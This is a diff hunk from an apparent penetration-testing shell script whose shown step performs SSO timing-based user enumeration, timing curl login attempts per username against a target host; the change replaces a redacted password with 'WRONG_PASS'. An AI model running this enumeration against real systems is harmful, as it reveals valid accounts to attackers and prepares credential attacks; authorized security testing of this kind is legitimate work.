@@ -207,7 +207,7 @@ echo "[*] SSO timing-based user enumeration"
 while read -r user; do
   START=$(date +%s%N)
   curl -sk -o /dev/null --max-time 15 --connect-timeout 10 \
-    "https://$TARGET/sso/login?username=$user&password=<REDACTED>" 2>/dev/null
+    "https://$TARGET/sso/login?username=$user&password=WRONG_PASS" 2>/dev/null
   END=$(date +%s%N)
   ELAPSED=$(( (END - START) / 1000000 ))
 
